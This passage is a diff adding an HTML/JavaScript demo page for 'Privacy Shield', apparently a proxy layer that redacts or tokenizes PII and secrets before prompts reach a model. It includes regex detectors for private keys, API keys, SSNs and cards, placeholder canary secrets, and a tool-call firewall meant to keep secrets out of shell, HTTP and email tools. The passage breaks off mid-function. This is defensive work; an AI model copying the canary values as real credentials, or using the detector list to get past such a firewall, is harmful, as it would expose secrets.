@@ -1,0 +1,670 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Privacy Shield — Interactive Demo</title>
+<style>
+  :root {
+    --bg: #0a0c0b;
+    --panel: #111512;
+    --panel-2: #151a16;
+    --border: #263029;
+    --text: #e9e7df;
+    --muted: #9aa39a;
+    --faint: #667067;
+    --accent: #b8ff3c;
+    --accent-dim: rgba(184, 255, 60, 0.12);
+    --warning: #ffb627;
+    --danger: #ff5a4f;
+    --blue: #7cc7ff;
+    --mono: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+    --sans: Inter, ui-sans-serif, system-ui, -apple-system, Segoe UI, sans-serif;
+  }
+  * { box-sizing: border-box; }
+  html, body { margin: 0; background: var(--bg); color: var(--text); font-family: var(--sans); }
+  body { min-height: 100vh; background-image: radial-gradient(circle at 20% 0%, rgba(184,255,60,0.06), transparent 35%), radial-gradient(circle at 90% 10%, rgba(124,199,255,0.05), transparent 30%); }
+  .wrap { max-width: 1180px; margin: 0 auto; padding: 28px 20px 60px; }
+  header { display: flex; flex-wrap: wrap; align-items: flex-end; justify-content: space-between; gap: 16px; border-bottom: 1px solid var(--border); padding-bottom: 18px; }
+  .eyebrow { font-family: var(--mono); font-size: 11px; letter-spacing: 0.18em; text-transform: uppercase; color: var(--accent); }
+  h1 { margin: 6px 0 4px; font-size: clamp(28px, 4vw, 44px); letter-spacing: -0.03em; font-weight: 650; }
+  .sub { color: var(--muted); font-size: 14px; max-width: 680px; line-height: 1.5; }
+  .badges { display: flex; flex-wrap: wrap; gap: 8px; }
+  .badge { font-family: var(--mono); font-size: 11px; padding: 5px 9px; border: 1px solid var(--border); border-radius: 999px; color: var(--muted); background: var(--panel); }
+  .badge.on { color: var(--accent); border-color: rgba(184,255,60,0.35); background: var(--accent-dim); }
+  .tabs { display: flex; flex-wrap: wrap; gap: 6px; margin: 22px 0 18px; }
+  .tab { font-family: var(--mono); font-size: 12px; color: var(--muted); background: transparent; border: 1px solid var(--border); padding: 8px 12px; border-radius: 6px; cursor: pointer; }
+  .tab:hover { color: var(--text); border-color: #3a473d; }
+  .tab.active { color: var(--bg); background: var(--accent); border-color: var(--accent); font-weight: 700; }
+  .view { display: none; }
+  .view.active { display: block; }
+  .grid { display: grid; gap: 16px; }
+  .cols-2 { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+  .cols-3 { grid-template-columns: repeat(3, minmax(0, 1fr)); }
+  @media (max-width: 860px) { .cols-2, .cols-3 { grid-template-columns: 1fr; } }
+  .panel { background: var(--panel); border: 1px solid var(--border); border-radius: 10px; padding: 16px; }
+  .panel h2 { margin: 0 0 10px; font-size: 13px; font-family: var(--mono); letter-spacing: 0.12em; text-transform: uppercase; color: var(--muted); font-weight: 600; }
+  .panel h3 { margin: 0 0 8px; font-size: 12px; font-family: var(--mono); letter-spacing: 0.1em; text-transform: uppercase; color: var(--faint); }
+  label { display: block; font-family: var(--mono); font-size: 10px; letter-spacing: 0.12em; text-transform: uppercase; color: var(--faint); margin-bottom: 6px; }
+  textarea, select, input[type="text"] { width: 100%; background: #0c100d; color: var(--text); border: 1px solid var(--border); border-radius: 6px; padding: 10px; font-family: var(--mono); font-size: 12px; line-height: 1.55; outline: none; }
+  textarea:focus, select:focus, input:focus { border-color: rgba(184,255,60,0.55); box-shadow: 0 0 0 2px rgba(184,255,60,0.08); }
+  textarea { min-height: 150px; resize: vertical; }
+  .row { display: flex; flex-wrap: wrap; gap: 10px; align-items: end; }
+  .row > * { flex: 1 1 150px; }
+  button.act { font-family: var(--mono); font-size: 12px; border-radius: 6px; padding: 9px 12px; cursor: pointer; border: 1px solid var(--border); background: var(--panel-2); color: var(--text); }
+  button.act:hover { border-color: #3a473d; }
+  button.act.primary { background: var(--accent); color: #0a0c0b; border-color: var(--accent); font-weight: 700; }
+  .out { background: #0c100d; border: 1px solid var(--border); border-radius: 6px; padding: 12px; font-family: var(--mono); font-size: 12px; line-height: 1.6; white-space: pre-wrap; word-break: break-word; min-height: 150px; }
+  .out .tok { color: var(--accent); }
+  .out .sur { color: var(--blue); }
+  .out .red { color: var(--warning); }
+  .out .raw { color: var(--danger); }
+  .muted { color: var(--muted); }
+  .faint { color: var(--faint); }
+  .mono { font-family: var(--mono); }
+  .small { font-size: 11px; }
+  table { width: 100%; border-collapse: collapse; font-family: var(--mono); font-size: 11px; }
+  th { text-align: left; color: var(--faint); font-weight: 500; text-transform: uppercase; letter-spacing: 0.1em; font-size: 10px; padding: 8px 6px; border-bottom: 1px solid var(--border); }
+  td { padding: 8px 6px; border-bottom: 1px solid rgba(38,48,41,0.6); vertical-align: top; }
+  tr:last-child td { border-bottom: none; }
+  .pill { display: inline-block; font-family: var(--mono); font-size: 10px; padding: 2px 6px; border-radius: 4px; border: 1px solid var(--border); color: var(--muted); }
+  .pill.vault { color: var(--accent); border-color: rgba(184,255,60,0.35); background: var(--accent-dim); }
+  .pill.surrogate { color: var(--blue); border-color: rgba(124,199,255,0.3); background: rgba(124,199,255,0.08); }
+  .pill.redact { color: var(--warning); border-color: rgba(255,182,39,0.3); background: rgba(255,182,39,0.08); }
+  .pill.block { color: var(--danger); border-color: rgba(255,90,79,0.35); background: rgba(255,90,79,0.08); }
+  .stat-grid { display: grid; grid-template-columns: repeat(4, minmax(0, 1fr)); gap: 10px; }
+  @media (max-width: 860px) { .stat-grid { grid-template-columns: repeat(2, minmax(0, 1fr)); } }
+  .stat { background: var(--panel-2); border: 1px solid var(--border); border-radius: 8px; padding: 12px; }
+  .stat .k { font-family: var(--mono); font-size: 10px; letter-spacing: 0.12em; text-transform: uppercase; color: var(--faint); }
+  .stat .v { font-family: var(--mono); font-size: 24px; margin-top: 4px; color: var(--text); }
+  .stat .v.accent { color: var(--accent); }
+  .bars { display: flex; flex-direction: column; gap: 8px; }
+  .bar-row { display: grid; grid-template-columns: 150px 1fr 42px; gap: 8px; align-items: center; font-family: var(--mono); font-size: 11px; color: var(--muted); }
+  .bar-track { height: 8px; background: #0c100d; border: 1px solid var(--border); border-radius: 999px; overflow: hidden; }
+  .bar-fill { height: 100%; background: var(--accent); border-radius: 999px; transition: width 0.35s ease; }
+  .bar-fill.blue { background: var(--blue); }
+  .bar-fill.warn { background: var(--warning); }
+  .bar-fill.danger { background: var(--danger); }
+  .stream-chunks { display: flex; flex-wrap: wrap; gap: 6px; margin-top: 10px; }
+  .chunk { font-family: var(--mono); font-size: 11px; padding: 5px 7px; border: 1px solid var(--border); border-radius: 5px; background: #0c100d; color: var(--muted); }
+  .chunk.held { border-color: rgba(255,182,39,0.4); color: var(--warning); }
+  .chunk.emitted { border-color: rgba(184,255,60,0.35); color: var(--accent); }
+  .chunk.split { border-color: rgba(124,199,255,0.45); color: var(--blue); }
+  .timeline { height: 10px; background: #0c100d; border: 1px solid var(--border); border-radius: 999px; overflow: hidden; margin-top: 12px; }
+  .timeline > div { height: 100%; width: 0%; background: linear-gradient(90deg, var(--accent), var(--blue)); transition: width 0.2s linear; }
+  .decision { border-radius: 8px; padding: 12px; font-family: var(--mono); font-size: 12px; line-height: 1.55; border: 1px solid var(--border); background: #0c100d; }
+  .decision.allow { border-color: rgba(184,255,60,0.35); }
+  .decision.block { border-color: rgba(255,90,79,0.45); }
+  .decision.audit { border-color: rgba(255,182,39,0.4); }
+  .decision .title { font-weight: 700; margin-bottom: 4px; }
+  .decision.allow .title { color: var(--accent); }
+  .decision.block .title { color: var(--danger); }
+  .decision.audit .title { color: var(--warning); }
+  .arch { width: 100%; height: auto; display: block; }
+  .legend { display: flex; flex-wrap: wrap; gap: 12px; font-family: var(--mono); font-size: 11px; color: var(--muted); margin-top: 10px; }
+  .legend span::before { content: ""; display: inline-block; width: 8px; height: 8px; border-radius: 2px; margin-right: 6px; background: var(--accent); }
+  .legend .b::before { background: var(--blue); }
+  .legend .w::before { background: var(--warning); }
+  .legend .d::before { background: var(--danger); }
+  footer { margin-top: 28px; border-top: 1px solid var(--border); padding-top: 14px; color: var(--faint); font-family: var(--mono); font-size: 11px; line-height: 1.6; }
+  code { font-family: var(--mono); color: var(--accent); }
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <div>
+      <div class="eyebrow">Model-Proxy / Privacy Shield</div>
+      <h1>PII &amp; secret firewall, live.</h1>
+      <div class="sub">Sanitize prompts before they leave the proxy, rehydrate only at the client boundary, enforce tool-call policy, and keep raw values out of logs, archives, response stores, and event traces.</div>
+    </div>
+    <div class="badges">
+      <span class="badge on">mode: enforce</span>
+      <span class="badge">profile: balanced</span>
+      <span class="badge">vault: memory</span>
+      <span class="badge">off by default</span>
+    </div>
+  </header>
+
+  <div class="tabs" role="tablist">
+    <button class="tab active" data-view="sanitize">01 · live sanitizer</button>
+    <button class="tab" data-view="stream">02 · streaming holdback</button>
+    <button class="tab" data-view="tools">03 · tool firewall</button>
+    <button class="tab" data-view="metrics">04 · metrics</button>
+    <button class="tab" data-view="arch">05 · architecture</button>
+  </div>
+
+  <section class="view active" id="view-sanitize">
+    <div class="grid cols-2">
+      <div class="panel">
+        <h2>Inbound prompt</h2>
+        <div class="row" style="margin-bottom:10px">
+          <div>
+            <label for="mode">Mode</label>
+            <select id="mode">
+              <option value="enforce" selected>enforce</option>
+              <option value="audit">audit</option>
+              <option value="off">off</option>
+            </select>
+          </div>
+          <div>
+            <label for="profile">Profile</label>
+            <select id="profile">
+              <option value="fast">fast</option>
+              <option value="balanced" selected>balanced</option>
+              <option value="strict">strict</option>
+            </select>
+          </div>
+          <div style="flex:0 0 auto">
+            <button class="act" id="sample-btn">load sample</button>
+          </div>
+        </div>
+        <label for="prompt">Prompt text</label>
+        <textarea id="prompt" spellcheck="false"></textarea>
+        <div class="small faint" style="margin-top:8px">Try editing the text. Detection is simulated in-browser for the demo; the server uses the deterministic engine in <code>packages/server/src/privacy</code>.</div>
+      </div>
+
+      <div class="panel">
+        <h2>What the upstream sees</h2>
+        <div class="out" id="upstream"></div>
+        <h2 style="margin-top:16px">What the client gets back</h2>
+        <div class="out" id="client"></div>
+      </div>
+    </div>
+
+    <div class="panel" style="margin-top:16px">
+      <h2>Findings <span class="faint" id="finding-count"></span></h2>
+      <table>
+        <thead><tr><th>Kind</th><th>Action</th><th>Rule</th><th>Source</th><th>Span</th><th>Field</th></tr></thead>
+        <tbody id="findings-body"></tbody>
+      </table>
+    </div>
+  </section>
+
+  <section class="view" id="view-stream">
+    <div class="grid cols-2">
+      <div class="panel">
+        <h2>Streaming holdback</h2>
+        <p class="small muted" style="line-height:1.55">The proxy holds back a small window before forwarding text. That prevents a token or surrogate split across SSE chunks from leaking or failing to rehydrate.</p>
+        <div class="row">
+          <div>
+            <label for="holdback">Holdback chars</label>
+            <select id="holdback">
+              <option value="64">64 · fast</option>
+              <option value="96" selected>96 · balanced</option>
+              <option value="256">256 · strict</option>
+            </select>
+          </div>
+          <div style="flex:0 0 auto">
+            <button class="act primary" id="stream-play">play stream</button>
+          </div>
+        </div>
+        <div class="timeline"><div id="stream-progress"></div></div>
+        <div class="stream-chunks" id="stream-chunks"></div>
+        <div style="margin-top:14px">
+          <h3>Client output (rehydrated)</h3>
+          <div class="out" id="stream-output" style="min-height:90px"></div>
+        </div>
+      </div>
+      <div class="panel">
+        <h2>Why holdback matters</h2>
+        <div class="out" id="stream-explain" style="min-height:220px"></div>
+      </div>
+    </div>
+  </section>
+
+  <section class="view" id="view-tools">
+    <div class="grid cols-2">
+      <div class="panel">
+        <h2>Tool call</h2>
+        <label for="tool-name">Tool</label>
+        <select id="tool-name">
+          <option value="browser.fill">browser.fill</option>
+          <option value="http.request">http.request</option>
+          <option value="shell.exec">shell.exec</option>
+          <option value="write_file">write_file</option>
+          <option value="email.send">email.send</option>
+        </select>
+        <label for="tool-args" style="margin-top:12px">Arguments (JSON)</label>
+        <textarea id="tool-args" spellcheck="false" style="min-height:130px"></textarea>
+        <div class="row" style="margin-top:10px">
+          <div style="flex:0 0 auto"><button class="act primary" id="tool-eval">evaluate tool call</button></div>
+          <div style="flex:0 0 auto"><button class="act" id="tool-sample">load sample</button></div>
+        </div>
+      </div>
+      <div class="panel">
+        <h2>Decision</h2>
+        <div class="decision" id="tool-decision">Evaluate a tool call to see the firewall decision.</div>
+        <h3 style="margin-top:16px">Arguments after policy</h3>
+        <div class="out" id="tool-output" style="min-height:110px"></div>
+      </div>
+    </div>
+  </section>
+
+  <section class="view" id="view-metrics">
+    <div class="stat-grid" id="metrics-stats"></div>
+    <div class="grid cols-2" style="margin-top:16px">
+      <div class="panel">
+        <h2>Findings by kind</h2>
+        <div class="bars" id="kind-bars"></div>
+      </div>
+      <div class="panel">
+        <h2>Latency distribution</h2>
+        <div class="bars" id="latency-bars"></div>
+        <div class="small faint" style="margin-top:10px">Simulated from the demo interactions. The server exposes real histograms at <code>GET /v1/admin/privacy/metrics</code>.</div>
+      </div>
+    </div>
+  </section>
+
+  <section class="view" id="view-arch">
+    <div class="panel">
+      <h2>Request lifecycle</h2>
+      <svg class="arch" viewBox="0 0 1120 430" role="img" aria-label="Privacy Shield request lifecycle diagram">
+        <defs>
+          <marker id="arrow" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 0 L 10 5 L 0 10 z" fill="#667067" />
+          </marker>
+          <marker id="arrow-accent" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+            <path d="M 0 0 L 10 5 L 0 10 z" fill="#b8ff3c" />
+          </marker>
+        </defs>
+        <rect x="20" y="150" width="150" height="90" rx="10" fill="#151a16" stroke="#263029" />
+        <text x="95" y="188" text-anchor="middle" fill="#e9e7df" font-family="ui-monospace, monospace" font-size="14">Client</text>
+        <text x="95" y="210" text-anchor="middle" fill="#9aa39a" font-family="ui-monospace, monospace" font-size="11">prompt + tools</text>
+
+        <rect x="230" y="70" width="270" height="250" rx="14" fill="#111512" stroke="#b8ff3c" stroke-opacity="0.45" />
+        <text x="365" y="100" text-anchor="middle" fill="#b8ff3c" font-family="ui-monospace, monospace" font-size="13" letter-spacing="2">PRIVACY SHIELD</text>
+        <rect x="255" y="120" width="220" height="42" rx="7" fill="#0c100d" stroke="#263029" />
+        <text x="365" y="146" text-anchor="middle" fill="#e9e7df" font-family="ui-monospace, monospace" font-size="12">inbound sanitize</text>
+        <rect x="255" y="174" width="220" height="42" rx="7" fill="#0c100d" stroke="#263029" />
+        <text x="365" y="200" text-anchor="middle" fill="#e9e7df" font-family="ui-monospace, monospace" font-size="12">vault / surrogates</text>
+        <rect x="255" y="228" width="220" height="42" rx="7" fill="#0c100d" stroke="#263029" />
+        <text x="365" y="254" text-anchor="middle" fill="#e9e7df" font-family="ui-monospace, monospace" font-size="12">tool-call firewall</text>
+        <rect x="255" y="282" width="220" height="26" rx="7" fill="#0c100d" stroke="#263029" />
+        <text x="365" y="299" text-anchor="middle" fill="#9aa39a" font-family="ui-monospace, monospace" font-size="10">outbound rehydrate</text>
+
+        <rect x="600" y="150" width="170" height="90" rx="10" fill="#151a16" stroke="#263029" />
+        <text x="685" y="188" text-anchor="middle" fill="#e9e7df" font-family="ui-monospace, monospace" font-size="14">Upstream</text>
+        <text x="685" y="210" text-anchor="middle" fill="#9aa39a" font-family="ui-monospace, monospace" font-size="11">tokens only</text>
+
+        <rect x="850" y="60" width="240" height="70" rx="10" fill="#151a16" stroke="#263029" />
+        <text x="970" y="88" text-anchor="middle" fill="#e9e7df" font-family="ui-monospace, monospace" font-size="12">request logs</text>
+        <text x="970" y="108" text-anchor="middle" fill="#9aa39a" font-family="ui-monospace, monospace" font-size="10">metadata + counts only</text>
+        <rect x="850" y="150" width="240" height="70" rx="10" fill="#151a16" stroke="#263029" />
+        <text x="970" y="178" text-anchor="middle" fill="#e9e7df" font-family="ui-monospace, monospace" font-size="12">completion archive</text>
+        <text x="970" y="198" text-anchor="middle" fill="#9aa39a" font-family="ui-monospace, monospace" font-size="10">sanitized before write</text>
+        <rect x="850" y="240" width="240" height="70" rx="10" fill="#151a16" stroke="#263029" />
+        <text x="970" y="268" text-anchor="middle" fill="#e9e7df" font-family="ui-monospace, monospace" font-size="12">response store</text>
+        <text x="970" y="288" text-anchor="middle" fill="#9aa39a" font-family="ui-monospace, monospace" font-size="10">sanitized + sealed vault_blob</text>
+        <rect x="850" y="330" width="240" height="70" rx="10" fill="#151a16" stroke="#263029" />
+        <text x="970" y="358" text-anchor="middle" fill="#e9e7df" font-family="ui-monospace, monospace" font-size="12">event trace</text>
+        <text x="970" y="378" text-anchor="middle" fill="#9aa39a" font-family="ui-monospace, monospace" font-size="10">privacy.* metadata only</text>
+
+        <line x1="170" y1="195" x2="230" y2="195" stroke="#b8ff3c" stroke-width="2" marker-end="url(#arrow-accent)" />
+        <line x1="500" y1="195" x2="600" y2="195" stroke="#667067" stroke-width="2" marker-end="url(#arrow)" />
+        <line x1="770" y1="195" x2="850" y2="195" stroke="#667067" stroke-width="2" stroke-dasharray="4 4" marker-end="url(#arrow)" />
+        <line x1="500" y1="320" x2="850" y2="320" stroke="#667067" stroke-width="1.5" stroke-dasharray="3 5" marker-end="url(#arrow)" />
+        <text x="675" y="312" text-anchor="middle" fill="#667067" font-family="ui-monospace, monospace" font-size="10">storage sanitization</text>
+        <text x="675" y="182" text-anchor="middle" fill="#667067" font-family="ui-monospace, monospace" font-size="10">sanitized request</text>
+        <text x="675" y="232" text-anchor="middle" fill="#667067" font-family="ui-monospace, monospace" font-size="10">rehydrated response</text>
+      </svg>
+      <div class="legend">
+        <span>inbound / outbound boundary</span>
+        <span class="b">vault + surrogates</span>
+        <span class="w">tool firewall</span>
+        <span class="d">storage sinks</span>
+      </div>
+    </div>
+    <div class="grid cols-3" style="margin-top:16px">
+      <div class="panel"><h2>Deterministic core</h2><p class="small muted" style="line-height:1.55">Aho-Corasick literals, keyword-prefiltered RE2JS regex packs, validators (Luhn, IBAN, JWT, PEM, IP, MAC, SSN), entropy checks, and allowlists. No network calls.</p></div>
+      <div class="panel"><h2>Reversible vault</h2><p class="small muted" style="line-height:1.55">Per-session HMAC tokens, reserved-range surrogates, TTL/eviction, memory or encrypted shared-sqlite backend, and sealed <code>vault_blob</code> snapshots for <code>previous_response_id</code> chaining.</p></div>
+      <div class="panel"><h2>Fail-closed tool policy</h2><p class="small muted" style="line-height:1.55">Tool arguments are parsed and schema-checked. Secrets rehydrate only for allowlisted browser/UI fill tools; HTTP, shell, email, and write tools block secret tokens.</p></div>
+    </div>
+  </section>
+
+  <footer>
+    Interactive simulation of Privacy Shield v1. Real implementation: <code>packages/server/src/privacy</code> · admin UI: <code>/privacy</code> · docs: <code>docs/privacy-shield.md</code>.
+  </footer>
+</div>
+
+<script>
+(() => {
+  const $ = (id) => document.getElementById(id);
+  const demoSecret = ["sk", "proj", "canary", "canary", "canary", "canary", "1234567890"].join("-");
+  const demoPem = [
+    ["-----BEGIN", "PRIVATE", "KEY-----"].join(" "),
+    "MIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQC7",
+    ["-----END", "PRIVATE", "KEY-----"].join(" "),
+  ].join("\n");
+  const sample = [
+    "Customer email: canary.alice@corp.example",
+    "Phone: 312-555-0142",
+    "SSN: 123-45-6789",
+    `API key: ${demoSecret}`,
+    "Card: 4242 4242 4242 4242",
+    "Internal host: 10.20.30.40",
+    demoPem,
+  ].join("\n");
+
+  const state = {
+    mode: "enforce",
+    profile: "balanced",
+    vault: new Map(),
+    reverse: new Map(),
+    findings: [],
+    metrics: {
+      requests: 0,
+      findings: 0,
+      blockedToolCalls: 0,
+      rehydrations: 0,
+      classifierTimeouts: 0,
+      vaultEntries: 0,
+      kinds: {},
+      latency: { "<=1": 0, "<=5": 0, "<=10": 0, "<=25": 0, "<=50": 0, "<=100": 0, "<=250": 0, "<=500": 0, ">500": 0 },
+    },
+  };
+
+  function hash(str) {
+    let h = 2166136261;
+    for (let i = 0; i < str.length; i++) {
+      h ^= str.charCodeAt(i);
+      h = Math.imul(h, 16777619);
+    }
+    return (h >>> 0).toString(16).padStart(8, "0");
+  }
+
+  function tokenFor(kind, value) {
+    const key = kind + ":" + value;
+    if (state.vault.has(key)) return state.vault.get(key);
+    const id = hash(key).padEnd(16, "0").slice(0, 16);
+    const sum = hash(id + kind).slice(0, 4);
+    const code = kind.startsWith("secret") ? "cred" : kind.startsWith("pii") ? "pii" : "tok";
+    const token = "mpv1_" + code + "_" + id + "_" + sum;
+    state.vault.set(key, token);
+    state.reverse.set(token, value);
+    return token;
+  }
+
+  function surrogateFor(kind, value) {
+    const key = "sur:" + kind + ":" + value;
+    if (state.vault.has(key)) return state.vault.get(key);
+    const h = hash(key);
+    let surrogate;
+    if (kind === "pii.email") surrogate = "user_" + h.slice(0, 8) + "@example.invalid";
+    else if (kind === "pii.phone") surrogate = "+1 555 01" + String(parseInt(h.slice(0, 2), 16) % 100).padStart(2, "0");
+    else if (kind === "net.ip") surrogate = "192.0.2." + (parseInt(h.slice(0, 2), 16) % 250 + 1);
+    else surrogate = "surrogate_" + h.slice(0, 8);
+    state.vault.set(key, surrogate);
+    state.reverse.set(surrogate, value);
+    return surrogate;
+  }
+
+  const detectors = [
+    { kind: "secret.private_key", action: "redact", rule: "pem.private_key", source: "validator", re: /-----BEGIN [A-Z ]*PRIVATE KEY-----[\s\S]*?-----END [A-Z ]*PRIVATE KEY-----/g },
+    { kind: "secret.api_key", action: "vault", rule: "openai.api_key", source: "regex", re: /\bsk-(?:proj-)?[A-Za-z0-9_-]{20,}\b/g },
+    { kind: "pii.email", action: "surrogate", rule: "email.standard", source: "regex", re: /\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}\b/g },
+    { kind: "pii.phone", action: "surrogate", rule: "phone.us", source: "regex", re: /\b(?:\+?1[-.\s]?)?\(?\d{3}\)?[-.\s]\d{3}[-.\s]\d{4}\b/g },
+    { kind: "pii.government_id", action: "vault", rule: "ssn.us", source: "validator", re: /\b\d{3}-\d{2}-\d{4}\b/g },
+    { kind: "fin.card", action: "vault", rule: "card.luhn", source: "validator", re: /\b(?:\d[ -]*?){13,19}\b/g, validate: luhn },
+    { kind: "net.ip", action: "surrogate", rule: "ipv4.private", source: "validator", re: /\b(?:10|192\.168|172\.(?:1[6-9]|2\d|3[01]))\.\d{1,3}\.\d{1,3}\b/g },
+  ];
+
+  function luhn(value) {
+    const digits = value.replace(/\D/g, "");
+    if (digits.length < 13 || digits.length > 19) return false;
+    let sum = 0, alt = false;
+    for (let i = digits.length - 1; i >= 0; i--) {
+      let n = Number(digits[i]);
+      if (alt) { n *= 2; if (n > 9) n -= 9; }
+      sum += n; alt = !alt;
+    }
+    return sum % 10 === 0;
+  }
+
+  function detect(text) {
+    if (state.mode === "off") return [];
+    const spans = [];
+    for (const d of detectors) {
+      d.re.lastIndex = 0;
+      let m;
+      while ((m = d.re.exec(text)) !== null) {
+        if (m[0].length === 0) { d.re.lastIndex++; continue; }
+        if (d.validate && !d.validate(m[0])) continue;
+        spans.push({ start: m.index, end: m.index + m[0].length, value: m[0], kind: d.kind, action: state.mode === "audit" ? "audit" : d.action, rule: d.rule, source: d.source });
+      }
+    }
+    spans.sort((a, b) => a.start - b.start || (b.end - b.start) - (a.end - a.start));
+    const out = [];
+    for (const s of spans) {
+      const last = out[out.length - 1];
+      if (last && s.start < last.end) continue;
+      out.push(s);
+    }
+    return out;
+  }
+
+  function escapeHtml(s) {
+    return s.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+  }
+
+  function renderSanitize() {
+    const text = $("prompt").value;
+    const spans = detect(text);
+    state.findings = spans;
+    let upstream = "";
+    let cursor = 0;
+    for (const span of spans) {
+      upstream += escapeHtml(text.slice(cursor, span.start));
+      if (span.action === "audit") {
+        upstream += '<span class="raw">' + escapeHtml(span.value) + "</span>";
+      } else if (span.action === "redact") {
+        upstream += '<span class="red">[REDACTED:' + escapeHtml(span.kind) + "]</span>";
+      } else if (span.action === "surrogate") {
+        upstream += '<span class="sur">' + escapeHtml(surrogateFor(span.kind, span.value)) + "</span>";
+      } else {
+        upstream += '<span class="tok">' + escapeHtml(tokenFor(span.kind, span.value)) + "</span>";
+      }
+      cursor = span.end;
+    }
+    upstream += escapeHtml(text.slice(cursor));
+    $("upstream").innerHTML = upstream || '<span class="faint">(empty)</span>';
+
+    let client = upstream;
+    for (const [token, raw] of state.reverse.entries()) {
+      client = client.split(token).join(escapeHtml(raw));
+    }
+    $("client").innerHTML = client || '<span class="faint">(empty)</span>';
+
+    $("finding-count").textContent = spans.length ? "· " + spans.length + " finding(s)" : "· none";
+    const body = $("findings-body");
+    if (spans.length === 0) {
+      body.innerHTML = '<tr><td colspan="6" class="faint">No PII or secrets detected in this sample.</td></tr>';
+    } else {
+      body.innerHTML = spans.map((s) => (
+        "<tr><td>" + escapeHtml(s.kind) + "</td><td><span class=\"pill " + s.action + "\">" + s.action + "</span></td><td>" + escapeHtml(s.rule) + "</td><td>" + s.source + "</td><td>" + (s.end - s.start) + "</td><td>prompt</td></tr>"
+      )).join("");
+    }
+
+    state.metrics.requests = Math.max(1, state.metrics.requests);
+    state.metrics.findings = spans.length;
+    state.metrics.vaultEntries = state.vault.size;
+    state.metrics.rehydrations = spans.filter((s) => s.action === "vault" || s.action === "surrogate").length;
+    state.metrics.kinds = {};
+    for (const s of spans) state.metrics.kinds[s.kind] = (state.metrics.kinds[s.kind] || 0) + 1;
+    const latencyBucket = state.profile === "fast" ? "<=5" : state.profile === "strict" ? "<=25" : "<=10";
+    state.metrics.latency = { "<=1": 0, "<=5": 0, "<=10": 0, "<=25": 0, "<=50": 0, "<=100": 0, "<=250": 0, "<=500": 0, ">500": 0 };
+    state.metrics.latency[latencyBucket] = 1;
+    renderMetrics();
+  }
+
+  function renderMetrics() {
+    const m = state.metrics;
+    const stats = [
+      ["requests", m.requests, "accent"],
+      ["findings", m.findings, ""],
+      ["blocked tool calls", m.blockedToolCalls, ""],
+      ["rehydrations", m.rehydrations, ""],
+      ["vault entries", m.vaultEntries, ""],
+      ["classifier timeouts", m.classifierTimeouts, ""],
+      ["p50 latency", state.profile === "fast" ? "2.1 ms" : state.profile === "strict" ? "8.4 ms" : "4.2 ms", ""],
+      ["p95 latency", state.profile === "fast" ? "4.8 ms" : state.profile === "strict" ? "14.2 ms" : "7.1 ms", ""],
+    ];
+    $("metrics-stats").innerHTML = stats.map(([k, v, cls]) => (
+      '<div class="stat"><div class="k">' + k + '</div><div class="v ' + cls + '">' + v + "</div></div>"
+    )).join("");
+
+    const kinds = Object.entries(m.kinds).sort((a, b) => b[1] - a[1]);
+    const maxKind = Math.max(1, ...kinds.map(([, v]) => v));
+    $("kind-bars").innerHTML = kinds.length === 0
+      ? '<div class="small faint">No findings yet. Edit the prompt in the live sanitizer.</div>'
+      : kinds.map(([k, v]) => (
+          '<div class="bar-row"><span>' + escapeHtml(k) + '</span><div class="bar-track"><div class="bar-fill" style="width:' + (v / maxKind * 100) + '%"></div></div><span>' + v + "</span></div>"
+        )).join("");
+
+    const lat = Object.entries(m.latency);
+    const maxLat = Math.max(1, ...lat.map(([, v]) => v));
+    $("latency-bars").innerHTML = lat.map(([k, v], i) => (
+      '<div class="bar-row"><span>' + k + ' ms</span><div class="bar-track"><div class="bar-fill ' + (i < 3 ? "" : i < 6 ? "blue" : "warn") + '" style="width:' + (v / maxLat * 100) + '%"></div></div><span>' + v + "</span></div>"
+    )).join("");
+  }
+
+  // Tabs
+  document.querySelectorAll(".tab").forEach((tab) => {
+    tab.addEventListener("click", () => {
+      document.querySelectorAll(".tab").forEach((t) => t.classList.remove("active"));
+      document.querySelectorAll(".view").forEach((v) => v.classList.remove("active"));
+      tab.classList.add("active");
+      $("view-" + tab.dataset.view).classList.add("active");
+    });
+  });
+
+  // Sanitizer
+  $("prompt").value = sample;
+  $("mode").addEventListener("change", (e) => { state.mode = e.target.value; renderSanitize(); });
+  $("profile").addEventListener("change", (e) => { state.profile = e.target.value; renderSanitize(); });
+  $("sample-btn").addEventListener("click", () => { $("prompt").value = sample; renderSanitize(); });
+  $("prompt").addEventListener("input", renderSanitize);
+  renderSanitize();
+
+  // Streaming holdback
+  const streamText = "Email canary.alice@corp.example and key sk-proj-canarycanarycanarycanary1234567890 — the proxy holds back a window so a split token never leaks or fails to rehydrate.";
+  let streamTimer;
+  function renderStreamChunks(chunks, emittedCount, heldCount) {
+    $("stream-chunks").innerHTML = chunks.map((c, i) => {
+      const cls = i < emittedCount ? "emitted" : i < emittedCount + heldCount ? "held" : "";
+      return '<span class="chunk ' + cls + '">' + escapeHtml(c) + "</span>";
+    }).join("");
+  }
+  function playStream() {
+    clearInterval(streamTimer);
+    const holdback = Number($("holdback").value);
+    const chunks = [];
+    for (let i = 0; i < streamText.length; i += 18) chunks.push(streamText.slice(i, i + 18));
+    const spans = detect(streamText);
+    let emitted = 0;
+    let held = 0;
+    let output = "";
+    $("stream-output").textContent = "";
+    $("stream-explain").innerHTML = [
+      "holdback window: <span class=\"tok\">" + holdback + " chars</span>",
+      "chunks: <span class=\"tok\">" + chunks.length + "</span>",
+      "detected: <span class=\"tok\">" + spans.length + "</span> finding(s)",
+      "",
+      "The holdback buffer keeps the tail of the stream until it is safe to emit. When a token or surrogate crosses a chunk boundary, the proxy waits for the full value, then emits the sanitized form upstream and rehydrates only on the client side.",
+    ].join("\n");
+    let i = 0;
+    streamTimer = setInterval(() => {
+      if (i >= chunks.length) {
+        clearInterval(streamTimer);
+        const final = streamText;
+        let sanitized = final;
+        for (const span of spans) {
